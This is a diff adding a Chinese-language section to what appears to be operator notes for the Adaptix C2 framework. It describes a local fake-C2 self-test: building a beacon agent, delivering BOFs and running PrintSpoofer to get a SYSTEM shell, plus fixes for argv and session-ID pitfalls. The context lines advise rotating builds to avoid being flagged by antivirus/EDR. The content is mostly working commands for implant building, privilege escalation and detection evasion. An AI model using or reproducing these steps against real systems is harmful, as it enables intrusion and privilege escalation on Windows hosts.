@@ -130,3 +130,25 @@ type C:\temp\who.txt
 
 同一个样本跑多次会被本机杀软/EDR 记住（行为与文件都会被拉黑）。失败一次就换构建，
 间隔至少一天，或换系统快照。
+
+## 8. 本地假 C2 自测（不需要在客户端手点）
+
+```powershell
+# 1) 生成测试 agent profile（127.0.0.1:8443，key 00112233445566778899aabbccddeeff）
+python scripts/make_test_profile.py --out D:\Adaptix\sec2\.axwork\beacon\profile.txt
+# 2) 编一个回调本机的 agent
+pwsh -File D:\Adaptix\sec2\tools\build-beacon-local.ps1 -Transport http -Arch x64 -Format Exe
+#    -> .axwork\beacon-http-Exe\agent.x64.exe
+# 3) 假监听 + 下发 BOF（另一窗口先把 agent 跑起来）
+python scripts/test_bof.py --bof bin\potato_tail.x64.o --mode 0 --port 8443
+python scripts/test_bof.py --bof bin\pe_run.x64.o --pe bin\upstream\PrintSpoofer.x64.exe `
+       --argstr 'PrintSpoofer.exe -d 1 -c "cmd.exe /c whoami > C:\Temp\w.txt"' --port 8443
+```
+
+### 实测得到的两个坑
+- **argv[0] 必须是程序名**：`wmain(argc,argv)` 拿到的 argv[0] 若直接是 `-d`，参数解析会错位
+  → axs 的 `potato up <name> [args]` 会自动在命令行前补 `<name>.<arch>.exe`。
+- **PrintSpoofer 在会话 1 里要用 `-d <session>`**：不带 `-d` 时 SYSTEM 令牌的 SessionId 是 0，
+  `CreateProcessAsUser` 返回 ERROR_ACCESS_DENIED(5)。带上 `-d <当前会话号>`（`(Get-Process -Id $PID).SessionId`）
+  会先 `SetTokenInformation(TokenSessionId)`，随后 `[+] CreateProcessAsUser() OK`。
+  实测：`-d 1 -c "cmd.exe /c whoami > w.txt"` → w.txt 内容 `nt authority\system`。
